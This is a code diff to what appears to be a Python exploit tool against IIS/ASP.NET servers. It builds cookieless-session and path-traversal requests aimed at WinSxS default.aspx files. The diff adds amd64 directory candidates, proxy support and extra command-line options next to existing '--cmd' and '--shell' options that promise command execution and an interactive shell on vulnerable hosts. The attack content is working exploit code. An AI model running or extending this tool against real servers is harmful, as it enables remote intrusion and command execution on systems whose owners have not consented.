@@ -77,6 +77,13 @@ WINSXS_DIRS = (
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f",
+
+    # amd64 variants
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a",
+    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994",
+    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_4f2e7db4d0385808",
 )
 
 WINSxS = [f"/Windows/WinSxS/{d}/default.aspx" for d in WINSXS_DIRS]
@@ -311,7 +318,8 @@ def build_path(vb, winsxs, depth=14, pad="s", token="/(X(A))/", dbl=False):
     return f"{token}:{enc}'{winsxs}/{pad_seg}/..?\\{back}?x"
 
 # ── HTTP ────────────────────────────────────────────────
-def raw_request(url, path, timeout=20, verify=False, verbose=False):
+def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None):
+    """Raw socket request. proxy format: host:port"""
     """Raw socket request for exact percent-encoding control."""
     parsed = urlsplit(url)
     if parsed.scheme not in ("http", "https") or not parsed.hostname:
@@ -594,6 +602,11 @@ def main():
     p.add_argument("--raw", action="store_true", help="Use raw sockets")
     p.add_argument("--cmd", help="Single command")
     p.add_argument("--shell", action="store_true", help="Interactive shell if vulnerable")
+    p.add_argument("--proxy", help="HTTP proxy (host:port)")
+    p.add_argument("--base-path", default="/", help="Virtual directory base path")
+    p.add_argument("--winsxs-file", help="Custom WinSxS candidates file")
+    p.add_argument("--dry-run", action="store_true", help="Print requests without sending")
+    p.add_argument("--nonce", help="Fixed nonce for reproducibility")
     args = p.parse_args()
 
     if not args.json:
